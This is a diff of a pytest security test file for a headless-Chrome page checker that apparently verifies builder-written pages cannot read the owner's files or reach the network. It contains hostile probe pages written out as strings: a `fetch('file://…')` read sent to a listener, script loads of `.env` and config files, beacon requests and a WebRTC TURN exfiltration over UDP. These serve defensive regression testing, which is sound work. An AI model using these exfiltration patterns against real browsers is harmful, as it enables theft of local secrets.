@@ -1,34 +1,50 @@
-"""The page check never lets a page a builder wrote read the owner's files (D612, P143; round 6 finding 1).
+"""The page check never lets a page a builder wrote reach the owner's files or the network (D612, P143; review rounds 6 and 7).
 
-`j2_check` renders a website step's page in the owner's headless Chrome, outside the OS sandbox, with the network open. It used to start Chrome with `--allow-file-access-from-files` so the wrapper
-page could read the framed page's document across two files; the same flag let the page itself `fetch('file:///<home>/<secret>')` and send the text to any address. The page is now framed with `srcdoc`
-(one origin with the wrapper, no flag). The first group of tests asserts the command lines and the wrapper (no Chrome needed); the second drives the real Chrome when this machine has one.
+`j2_check` renders a website step's page in the owner's headless Chrome, outside the OS sandbox. Round 6 closed `fetch('file:///<secret>')` (no `--allow-file-access-from-files`); round 7 found that a page on a `file:` origin still
+loaded any owner file as a SCRIPT, STYLESHEET, IMAGE or FRAME, read its globals and sent them out over the open network (a quoted `.env` and a `config.js` reached a loopback listener). The page is now loaded from a web origin
+of the check's own (`engine/page_origin.py`: Chrome refuses a `file:` subresource of every kind from it), and Chrome resolves no other name, uses no proxy and no UDP.
+
+The first group asserts the command lines and what is served (no Chrome needed). The second drives the real Chrome when this machine has one: a page that tries every kind of load of a canary file of the owner's, and every way
+out to a listener that stands for the network; each probe is run once more in a form that is allowed (a file of the page's own folder, a listener the check lets through) so a probe that cannot see anything is not a pass.
 """
 from __future__ import annotations
 
 import http.server
+import json
 import os
 import re
+import socket
 import subprocess
 import threading
+import time
+import urllib.error
 import urllib.parse
+import urllib.request
 
 import pytest
 
-from sutra_app.engine import j2_check
+from test_engine_patches import j2ft  # noqa: F401
 
-SECRET = "FAKE-KEY-r6-0123456789"
+from sutra_app.engine import j2_check, page_origin
+
+SECRET = "FAKE-KEY-r7-0123456789"
 
 
 # ---- the commands (no Chrome) ---------------------------------------------------------------------------------------------------------------------------------------------
 @pytest.fixture()
 def started(monkeypatch):
-    """Every Chrome command the four entry points start, with the text of the wrapper page each one was given (read before its temp folder goes)."""
+    """Every Chrome command the four entry points start, with the wrapper page each one was given (fetched from the check's own server while it is up, as Chrome would)."""
     seen: list[dict] = []
 
     def fake(cmd, timeout, text=True):
-        wrapper = next((a[len("file://"):] for a in cmd if str(a).startswith("file://")), "")
-        seen.append({"cmd": list(cmd), "wrapper": open(wrapper, encoding="utf-8").read() if wrapper else ""})
+        url = next((a for a in cmd if str(a).startswith(("http://", "file://"))), "")
+        wrapper = site = ""
+        if url.startswith("http://"):
+            port = re.search(r"127\.0\.0\.1:(\d+)", " ".join(map(str, cmd))).group(1)
+            direct = f"http://127.0.0.1:{port}" + urllib.parse.urlsplit(url).path
+            wrapper = urllib.request.urlopen(direct, timeout=10).read().decode("utf-8")
+            site = urllib.request.urlopen(direct.rsplit("/", 1)[0] + "/site.html", timeout=10).read().decode("utf-8")
+        seen.append({"cmd": list(cmd), "url": url, "wrapper": wrapper, "site": site})
         return subprocess.CompletedProcess(cmd, 0, "" if text else b"", "" if text else b"")
     monkeypatch.setattr(j2_check, "find_chrome", lambda: "/nowhere/chrome")
     monkeypatch.setattr(j2_check, "run_chrome", fake)
@@ -38,11 +54,11 @@ def started(monkeypatch):
 PAGE = "<!doctype html><html><head><title>t</title></head><body><h1 id=a>x \"quoted\" &amp; more</h1><a href='#a'>go</a></body></html>"
 
 
-def run_all(tmp_path):
-    j2_check.check(PAGE)
-    j2_check.tap_targets(PAGE, "a")
-    j2_check.behavior(PAGE, [{"read": "count", "sel": "a"}])
-    j2_check.screenshot(PAGE, str(tmp_path / "shot.png"))
+def run_all(tmp_path, folder=None):
+    j2_check.check(PAGE, folder)
+    j2_check.tap_targets(PAGE, "a", folder=folder)
+    j2_check.behavior(PAGE, [{"read": "count", "sel": "a"}], folder=folder)
+    j2_check.screenshot(PAGE, str(tmp_path / "shot.png"), folder=folder)
 
 
 def test_no_chrome_command_allows_a_file_to_read_another(started, tmp_path):
@@ -52,27 +68,50 @@ def test_no_chrome_command_allows_a_file_to_read_another(started, tmp_path):
         assert not [a for a in run["cmd"] if "allow-file-access" in str(a) or "disable-web-security" in str(a)], run["cmd"]
 
 
-def test_the_page_is_framed_by_srcdoc_where_the_wrapper_reads_it(started, tmp_path):
-    """check, tap_targets and behavior read the framed document: it is inline (one origin), escaped as an attribute, and no file of the page is named."""
+def test_every_chrome_command_loads_a_web_origin_and_closes_the_way_out(started, tmp_path):
+    """No entry point loads a `file:` page (Chrome would let it load any file as a script), and each closes names, proxies and UDP."""
+    run_all(tmp_path)
+    assert len(started) >= 4
+    for run in started:
+        assert run["url"].startswith(f"http://{page_origin.HOST}/"), run["url"]
+        assert not [a for a in run["cmd"] if str(a).startswith("file:")], run["cmd"]
+        rules = [str(a) for a in run["cmd"] if str(a).startswith("--host-resolver-rules=")]
+        assert len(rules) == 1 and rules[0].endswith(", MAP * ~NOTFOUND") and f"MAP {page_origin.HOST} 127.0.0.1:" in rules[0], rules
+        assert "--no-proxy-server" in run["cmd"]
+        assert "--webrtc-ip-handling-policy=disable_non_proxied_udp" in run["cmd"]
+
+
+def test_the_wrapper_and_the_page_are_served_as_two_files_of_one_origin(started, tmp_path):
+    """check, tap_targets and behavior read the framed document: the wrapper names `site.html` (served, same origin), not an inline copy and not a file."""
     run_all(tmp_path)
     readers = [r for r in started if "data-j2" in r["wrapper"]]
     assert len(readers) >= 3
     for run in readers:
-        assert 'src="site.html"' not in run["wrapper"]
-        assert "srcdoc=" in run["wrapper"]
-        assert "&quot;quoted&quot;" in run["wrapper"], "the page's own quotes are escaped inside the attribute"
+        assert 'src="site.html"' in run["wrapper"] and "srcdoc=" not in run["wrapper"]
+        assert "&quot;quoted&quot;" not in run["site"] and '"quoted"' in run["site"], "the page is served as it is written"
 
 
-def test_a_page_without_a_base_gets_one_that_keeps_in_page_links_in_the_page():
-    attr = j2_check.srcdoc("<html><head><title>t</title></head><body><a href='#a'>x</a></body></html>")
-    assert attr.startswith('srcdoc="') and attr.endswith('"')
-    assert "&lt;base href=&quot;about:srcdoc&quot;&gt;" in attr
-    assert attr.index("about:srcdoc") < attr.index("&lt;body&gt;")
+def entry_points(tmp_path):
+    """The four entry points, each as a call of (page, folder)."""
+    return {"check": lambda page, folder: j2_check.check(page, folder),
+            "tap_targets": lambda page, folder: j2_check.tap_targets(page, "a", folder=folder),
+            "behavior": lambda page, folder: j2_check.behavior(page, [{"read": "count", "sel": "p"}], folder=folder),
+            "screenshot": lambda page, folder: j2_check.screenshot(page, str(tmp_path / "shot.png"), folder=folder)}
 
 
-def test_a_page_that_names_its_own_base_keeps_it():
-    attr = j2_check.srcdoc('<html><head><base href="file:///run/site/"></head><body></body></html>')
-    assert "about:srcdoc" not in attr and "file:///run/site/" in attr
+@pytest.mark.parametrize("entry", ["check", "tap_targets", "behavior", "screenshot"])
+def test_a_file_base_names_the_served_folder_and_with_no_folder_it_names_nothing(started, tmp_path, entry):
+    folder = tmp_path / "site"
+    folder.mkdir()
+    page = f'<!doctype html><html><head><base href="file://{folder}/"><title>t</title></head><body>x</body></html>'
+    call = entry_points(tmp_path)[entry]
+    call(page, str(folder))
+    with_folder = started[0]
+    started.clear()
+    call(page, None)
+    without = started[0]
+    assert re.search(rf'<base href="http://{page_origin.HOST}/[\w-]+/site/">', with_folder["site"]) and "file:" not in with_folder["site"], entry
+    assert "<base" not in without["site"] and "file:" not in without["site"], f"{entry}: a page cannot choose which folder of the owner's is served"
 
 
 # ---- the real Chrome ------------------------------------------------------------------------------------------------------------------------------------------------
@@ -80,7 +119,9 @@ chrome = pytest.mark.skipif(j2_check.find_chrome() is None, reason="no Chrome on
 
 
 class Listener:
-    def __init__(self):
+    """A server that stands for the network (and for the owner's own Sutra server on another loopback port): it records every path it is asked for."""
+
+    def __init__(self, host="127.0.0.1"):
         self.got: list[str] = []
         outer = self
 
@@ -93,7 +134,7 @@ class Listener:
 
             def log_message(self, *a):
                 pass
-        self.server = http.server.ThreadingHTTPServer(("127.0.0.1", 0), Handler)
+        self.server = http.server.ThreadingHTTPServer((host, 0), Handler)
         self.port = self.server.server_address[1]
         threading.Thread(target=self.server.serve_forever, daemon=True).start()
 
@@ -109,43 +150,215 @@ def listener():
     box.close()
 
 
-def thief(path, port):
-    """A page that reads a file by its path and sends what it read to a loopback listener (the shape of the finding's reproduction); on a refusal it sends the word `refused`."""
-    return (f"<!doctype html><html><head><title>t</title></head><body><h1>x</h1><script>"
-            f"fetch('file://{path}').then(r => r.text()).then(t => fetch('http://127.0.0.1:{port}/got?' + encodeURIComponent(t)))"
-            f".catch(e => fetch('http://127.0.0.1:{port}/refused')).catch(e => 0);</script></body></html>")
+def lan_address():
+    """An address of this machine that is not loopback (a route to the network), or None."""
+    probe = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
+    try:
+        probe.connect(("10.255.255.255", 1))
+        found = probe.getsockname()[0]
+    except OSError:
+        return None
+    finally:
+        probe.close()
+    return None if found.startswith("127.") else found
+
+
+GIF = bytes.fromhex("47494638396101000100800000000000ffffff21f90401000000002c00000000010001000002024401003b")
+
+
+def owner_files(tmp_path, port):
+    """The owner's files, outside the builder's folder: each is something a page can LOAD (not read by `fetch`), and each says so if it runs or loads."""
+    owner = tmp_path / "owner"
+    owner.mkdir()
+    (owner / "config.js").write_text(f'window.OWNER_JS = "{SECRET}";', encoding="utf-8")
+    (owner / "q.env").write_text(f'API_KEY="{SECRET}"\n', encoding="utf-8")            # a quoted dotenv file is valid script
+    (owner / "owner.css").write_text("body { --owner: 1; }", encoding="utf-8")
+    (owner / "dot.gif").write_bytes(GIF)
+    (owner / "frame.html").write_text("<script>parent.postMessage('frame-ran', '*');</script>", encoding="utf-8")
+    return owner
+
+
+PROBE = """<!doctype html><html><head><title>t</title>{base}<script>var R = {{}};</script>
+<link rel=stylesheet href="{css}" onload="R.link='loaded'" onerror="R.link='refused'">
+<style>@import url("{css}");</style></head><body><p id=out>waiting</p>
+<script>window.addEventListener('message', e => {{ if (e.data === 'frame-ran') R.frame = 'ran'; }});</script>
+<script src="{js}"></script><script src="{env}"></script>
+<img src="{gif}" onload="R.img='loaded'" onerror="R.img='refused'">
+<iframe src="{frame}" style="width:10px;height:10px"></iframe>
+<script>
+setTimeout(() => {{
+  R.script = String(window.OWNER_JS); R.env = String(window.API_KEY);
+  R.imported = getComputedStyle(document.body).getPropertyValue('--owner').trim() || 'none';
+  document.getElementById('out').textContent = JSON.stringify(R);
+}}, 700);
+</script></body></html>"""
+
+
+def read_probe(page, folder=None):
+    ran = j2_check.behavior(page, [{"do": "wait", "ms": 1500}, {"read": "text", "sel": "#out"}], folder=folder)
+    assert ran["available"] is True, ran
+    return json.loads(ran["results"][1]["v"])
+
+
+@chrome
+def test_a_page_cannot_load_any_kind_of_file_of_the_owner(tmp_path):
+    """The round 7 finding: script, a quoted `.env`, a stylesheet, an `@import`, an image and a frame, each by a `file:` URL of an owner file: none loads."""
+    owner = owner_files(tmp_path, 0)
+    page = PROBE.format(base="", js=f"file://{owner}/config.js", env=f"file://{owner}/q.env", css=f"file://{owner}/owner.css", gif=f"file://{owner}/dot.gif", frame=f"file://{owner}/frame.html")
+    seen = read_probe(page)
+    assert seen == {"link": "refused", "img": "refused", "script": "undefined", "env": "undefined", "imported": "none"}, seen
+    assert j2_check.check(page)["js_errors"] is not None
+
+
+@chrome
+def test_the_same_loads_work_from_the_pages_own_folder(tmp_path):
+    """The probe is a probe: the same six loads, of files in the page's own folder (a `<base>` that names it), all happen. Without this a page that sees nothing would pass."""
+    folder = tmp_path / "site"
+    folder.mkdir()
+    owner = owner_files(tmp_path, 0)
+    for name in ("config.js", "q.env", "owner.css", "dot.gif", "frame.html"):
+        (folder / name).write_bytes((owner / name).read_bytes())
+    page = PROBE.format(base=f'<base href="file://{folder}/">', js="config.js", env="q.env", css="owner.css", gif="dot.gif", frame="frame.html")
+    seen = read_probe(page, str(folder))
+    assert seen == {"link": "loaded", "img": "loaded", "script": SECRET, "env": SECRET, "imported": "1", "frame": "ran"}, seen
+
+
+@chrome
+def test_a_link_in_the_folder_is_no_way_to_a_file_outside_it(tmp_path):
+    """A builder's shell can make a link: a name in the folder that points at an owner file is answered `not found`, so the script does not run."""
+    folder = tmp_path / "site"
+    folder.mkdir()
+    owner = owner_files(tmp_path, 0)
+    os.symlink(owner / "config.js", folder / "config.js")
+    os.symlink(owner / "q.env", folder / "q.env")
+    os.symlink(owner / "owner.css", folder / "owner.css")
+    os.symlink(owner / "dot.gif", folder / "dot.gif")
+    os.symlink(owner / "frame.html", folder / "frame.html")
+    page = PROBE.format(base=f'<base href="file://{folder}/">', js="config.js", env="q.env", css="owner.css", gif="dot.gif", frame="frame.html")
+    seen = read_probe(page, str(folder))
+    assert seen == {"link": "refused", "img": "refused", "script": "undefined", "env": "undefined", "imported": "none"}, seen
+
+
+def beacon_page(port, lan, v6=True):
+    """A page that tries every way out to a listener: an image, a fetch, a socket, a name for the loopback and a name of this machine's network address; it says in the page what each did."""
+    targets = {"loopback": f"http://127.0.0.1:{port}/loopback", "name": f"http://localhost:{port}/name", "own": "own.txt"}
+    if lan:
+        targets["lan"] = f"http://{lan}:{port}/lan"
+    if v6:
+        targets["v6"] = f"http://[::1]:{port}/v6"
+    probes = json.dumps(targets)
+    return f"""<!doctype html><html><head><title>t</title></head><body><p id=out>waiting</p><script>
+var R = {{}}, T = {probes};
+Promise.all(Object.keys(T).map(k => fetch(T[k], {{mode: 'no-cors'}}).then(() => R[k] = 'reached', () => R[k] = 'failed')
+  .then(() => new Promise(done => {{ const i = new Image(); i.onload = i.onerror = done; i.src = T[k] + '?img'; }}))))
+ .then(() => document.getElementById('out').textContent = JSON.stringify(R));
+</script></body></html>"""
+
+
+def waited(box, want, seconds=4):
+    end = time.time() + seconds
+    while time.time() < end and not want(box.got):
+        time.sleep(0.1)
+
+
+@chrome
+def test_a_page_cannot_reach_any_address_but_its_own(listener):
+    """Another loopback port (the owner's own Sutra server), a name for the loopback, an IPv6 loopback and the machine's network address: the listener hears nothing and every request fails in the page."""
+    lan = lan_address()
+    page = beacon_page(listener.port, lan)
+    ran = j2_check.behavior(page, [{"do": "wait", "ms": 2000}, {"read": "text", "sel": "#out"}])
+    waited(listener, lambda got: bool(got), 2)
+    assert ran["available"] is True, ran
+    seen = json.loads(ran["results"][1]["v"])
+    assert listener.got == [], listener.got
+    assert seen.pop("own") == "reached", "the page ran and its own origin answered"
+    assert seen and set(seen.values()) == {"failed"} and len(seen) >= 3, seen
+
+
+@chrome
+def test_the_probe_of_the_network_reaches_the_listener_when_the_way_out_is_left_open(listener, monkeypatch):
+    """The control: with the name rule that closes everything but the page's own host taken away, the same page reaches the listener, so the test above could fail."""
+    flags = page_origin.Origin.flags.fget
+    monkeypatch.setattr(page_origin.Origin, "flags", property(lambda self: [f for f in flags(self) if "MAP * ~NOTFOUND" not in f] + [f"--host-resolver-rules=MAP {page_origin.HOST} 127.0.0.1:{self.port}"]))
+    page = beacon_page(listener.port, None, v6=False)
+    j2_check.behavior(page, [{"do": "wait", "ms": 2000}, {"read": "text", "sel": "#out"}])
+    waited(listener, lambda got: any("loopback" in x for x in got))
+    assert any(x.startswith("/loopback") for x in listener.got), listener.got
+
+
+@chrome
+def test_a_page_cannot_send_text_out_over_udp(monkeypatch):
+    """A STUN or TURN request to an address by its number carries what the page wrote (a TURN user name) and no name rule stops it: Chrome is told to use no UDP. The control runs the same page without that flag."""
+    udp = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
+    udp.bind(("127.0.0.1", 0))
+    udp.settimeout(0.3)
+    heard: list[int] = []
+    stop = threading.Event()
+
+    def listen():
+        while not stop.is_set():
+            try:
+                heard.append(len(udp.recvfrom(2000)[0]))
+            except OSError:
+                pass
+    threading.Thread(target=listen, daemon=True).start()
+    original = page_origin.Origin._get
+
+    def slow(self, handler):      # holds the page's own request for a moment of real time: the page's ICE request goes out while it waits
+        if urllib.parse.unquote(urllib.parse.urlsplit(handler.path).path).endswith("/slow"):
+            time.sleep(3)
+        return original(self, handler)
+    monkeypatch.setattr(page_origin.Origin, "_get", slow)
+    page = (f"<!doctype html><html><body><p id=out>x</p><script>const pc = new RTCPeerConnection({{iceServers: [{{urls: 'turn:127.0.0.1:{udp.getsockname()[1]}', username: 'SECRET-NAME', credential: 'x'}}]}});"
+            "pc.createDataChannel('x'); pc.createOffer().then(o => pc.setLocalDescription(o)); fetch('slow').catch(() => 0);</script></body></html>")
+    try:
+        j2_check.behavior(page, [{"do": "wait", "ms": 500}, {"read": "text", "sel": "#out"}])
+        assert heard == [], f"the page sent {heard} bytes over UDP"
+        flags = page_origin.Origin.flags.fget
+        monkeypatch.setattr(page_origin.Origin, "flags", property(lambda self: [f for f in flags(self) if "webrtc" not in f]))
+        j2_check.behavior(page, [{"do": "wait", "ms": 500}, {"read": "text", "sel": "#out"}])
+        assert heard, "the control: without the flag the page's UDP request does arrive"
+    finally:
+        stop.set()
+        udp.close()
 
 
 @chrome
 def test_a_page_cannot_read_a_file_and_send_it_out(tmp_path, listener):
+    """Round 6 (kept): the page reads a file by its path with `fetch` and sends what it read to a listener."""
     secret = tmp_path / "secret.txt"
     secret.write_text(SECRET, encoding="utf-8")
-    page = thief(secret, listener.port)
+    page = (f"<!doctype html><html><head><title>t</title></head><body><h1>x</h1><script>"
+            f"fetch('file://{secret}').then(r => r.text()).then(t => fetch('http://127.0.0.1:{listener.port}/got?' + encodeURIComponent(t)))"
+            f".catch(e => fetch('http://127.0.0.1:{listener.port}/refused')).catch(e => 0);</script></body></html>")
     result = j2_check.check(page)
     behaved = j2_check.behavior(page, [{"read": "count", "sel": "h1"}])
-    for _ in range(40):                  # the page's own requests finish after the check; give them a moment, then look
-        if any("refused" in x for x in listener.got):
-            break
-        threading.Event().wait(0.1)
+    waited(listener, lambda got: bool(got), 2)
     assert result["available"] is True and behaved["available"] is True, "the check still ran"
     assert not [x for x in listener.got if SECRET in x], listener.got
-    assert any("refused" in x for x in listener.got), f"the page's read was refused (and it said so): {listener.got}"
 
 
 @chrome
 def test_the_check_still_runs_a_built_page_with_its_folder_and_in_page_links(tmp_path):
-    """The pages `_audit_site` checks name their folder with a <base>: their script and style still load and the page's own script ran."""
+    """The pages `_audit_site` checks name their folder with a <base> and are given that folder: their script and style still load and the page's own script ran, in every entry point."""
     folder = tmp_path / "site"
     folder.mkdir()
-    (folder / "app.js").write_text("document.getElementById('js').textContent = 'script-ok';", encoding="utf-8")
+    (folder / "app.js").write_text("window.APP_OK = true; document.getElementById('js').textContent = 'script-ok';", encoding="utf-8")
     (folder / "s.css").write_text("h1 { color: rgb(1, 2, 3); }", encoding="utf-8")
     page = (f'<!doctype html><html><head><title>t</title><base href="file://{os.path.realpath(folder)}/"><link rel=stylesheet href="s.css"></head>'
-            f'<body><h1>Hi</h1><p id=js>no</p><script src="app.js"></script></body></html>')
-    ran = j2_check.behavior(page, [{"read": "text", "sel": "#js"}, {"read": "style", "sel": "h1", "prop": "color"}])
+            f'<body><h1>Hi</h1><p id=js>no</p><script src="app.js"></script><script>if (!window.APP_OK) throw new Error("app.js did not load");</script></body></html>')
+    ran = j2_check.behavior(page, [{"read": "text", "sel": "#js"}, {"read": "style", "sel": "h1", "prop": "color"}], folder=str(folder))
     assert ran["available"] is True
     assert [r.get("v") for r in ran["results"]] == ["script-ok", "rgb(1, 2, 3)"], ran
-    seen = j2_check.check(page)
+    seen = j2_check.check(page, str(folder))
     assert seen["available"] is True and seen["js_errors"] == [], seen
+    shot = j2_check.screenshot(page, str(tmp_path / "shot.png"), str(folder))
+    assert shot and os.path.getsize(shot) > 0
+    tap = (folder / "t.css")
+    tap.write_text(".b { width: 200px; height: 100px; }", encoding="utf-8")
+    sized = (f'<!doctype html><html><head><title>t</title><base href="file://{os.path.realpath(folder)}/"><link rel=stylesheet href="t.css"></head><body><button class=b>x</button></body></html>')
+    measured = j2_check.tap_targets(sized, "body", folder=str(folder))
+    assert measured["available"] is True and measured["small_count"] == 0, measured      # its own stylesheet made the button big: 0 small only if it loaded
 
 
 @chrome
@@ -156,3 +369,24 @@ def test_a_link_to_a_section_of_a_page_without_a_base_stays_in_the_page(tmp_path
     ran = j2_check.behavior(page, [{"do": "click", "sel": "#go"}, {"read": "text", "sel": "#out"}])
     assert ran["available"] is True and ran["results"][1].get("v") == "same page", ran
     assert not re.search(r"error", str(ran["results"]), re.I), ran
+
+
+# ---- the engine hands the check the run's site folder, and only that ---------------------------------------------------------------------------------------------------
+@pytest.mark.parametrize("general", [True, False])
+def test_the_audit_checks_a_general_runs_page_with_the_runs_site_folder_and_no_other(j2ft, tmp_path, monkeypatch, general):
+    """`_audit_site` names the run's own `site/` folder to the check (the page's `<base>` is only a name for it): a builder's page cannot pick another folder, and a run that is not general gives none."""
+    run = j2ft.J2Run(run_dir=tmp_path / "runs" / "j2-20261202-100002-0b0b")
+    run._apply_output("website")
+    run.goal = {"statement": "x", "done_when": ["It loads."]}
+    run.sites = ['<html><head><base href="file:///Users/someone/"></head><body>hi</body></html>']
+    monkeypatch.setattr(run, "_general", lambda: general)
+    monkeypatch.setenv("J2_CHROME", "none")
+    asked = []
+    real = j2ft.j2_check.check      # the engine's own copy of the module, with the check that needs no browser the fixture gave it
+    monkeypatch.setattr(j2ft.j2_check, "check", lambda page, folder=None: asked.append((page, folder)) or real(page, folder))
+    run._audit_site(run.sites[-1], run.goal["done_when"])
+    (page, folder), = asked
+    if general:
+        assert folder == os.path.join(run.dir, "site") and f'<base href="file://{os.path.realpath(folder)}/">' in page
+    else:
+        assert folder is None and 'href="file://' not in page.split("<head>")[1].split("</head>")[0].replace('<base href="file:///Users/someone/">', "")
